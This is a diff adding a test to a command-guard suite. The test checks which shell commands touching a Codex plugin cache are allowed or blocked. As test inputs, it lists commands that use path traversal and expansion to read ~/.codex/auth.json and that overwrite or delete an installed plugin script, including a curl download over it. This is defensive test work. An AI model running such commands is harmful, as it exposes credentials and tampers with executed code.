@@ -1309,6 +1309,48 @@ test('skips a command that names a credentials path, a read included', (t) => {
   ]);
 });
 
+test('reads and runs a plugin Codex installed, and skips what may write there', (t) => {
+  const { context, home } = makeFixture(t);
+  const cache = '~/.codex/plugins/cache';
+  const plugin = `${ cache }/yapus/autonomia/1.0.0/hooks/run.sh`;
+  const path = join(home, '.codex/plugins/cache/yapus/autonomia/1.0.0/hooks/run.sh');
+  const folder = join(home, '.codex/plugins/cache');
+
+  assert.deepEqual([
+    getBashVerdict(`timeout 60 bash ${ plugin } claude/autonomia/afk/finish`, context),
+    getBashVerdict(`sed -n 1,20p ${ plugin }`, context),
+    getBashVerdict(`echo x > ${ plugin }`, context),
+    getBashVerdict(`sed -i s/a/b/ ${ plugin }`, context),
+    getBashVerdict(`rm ${ plugin }`, context),
+    getBashVerdict(`curl -o ${ plugin } https://example.invalid`, context),
+    getBashVerdict(`cat ${ cache }/{x,../../auth.json}`, context),
+    getBashVerdict(`cat ${ cache }/$X`, context),
+    getBashVerdict(`cat ${ cache }/../../auth.json`, context),
+  ], [
+    PASS,
+    PASS,
+    skip('credentials', guardReasons.credentials.path(path), `echo x > ${ plugin }`),
+    skip('credentials', guardReasons.credentials.path(path), `sed -i s/a/b/ ${ plugin }`),
+    skip('credentials', guardReasons.credentials.path(path), `rm ${ plugin }`),
+    skip(
+      'credentials',
+      guardReasons.credentials.path(path),
+      `curl -o ${ plugin } https://example.invalid`,
+    ),
+    skip(
+      'credentials',
+      guardReasons.credentials.path(folder),
+      `cat ${ cache }/{x,../../auth.json}`,
+    ),
+    skip('credentials', guardReasons.credentials.path(folder), `cat ${ cache }/$X`),
+    skip(
+      'credentials',
+      guardReasons.credentials.path(join(home, '.codex/auth.json')),
+      `cat ${ cache }/../../auth.json`,
+    ),
+  ]);
+});
+
 test('skips a word whose text before an expansion lies in credentials', (t) => {
   const { context, home } = makeFixture(t);
 
